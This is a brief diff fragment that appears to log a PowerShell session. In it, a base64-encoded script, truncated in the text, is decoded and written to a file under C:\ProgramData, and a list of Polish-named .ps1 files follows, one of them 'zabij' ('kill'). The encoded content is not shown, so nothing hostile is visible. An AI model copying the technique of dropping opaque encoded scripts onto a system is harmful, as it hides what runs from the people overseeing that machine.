@@ -1,0 +1,8 @@
+> ps [IO.File]::WriteAllText('C:\ProgramData\kier\pomiar.ps1',[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('IyBwb21pYXIucHMxIFtjb2xkXSA6IGFm …  [0.3 s]
+pomiar.ps1 2931
+stan.ps1 1169
+stan2.ps1 1187
+stare.ps1 466
+stare2.ps1 556
+zabij.ps1 766
+> bez-zrzutu   [0.0 s]
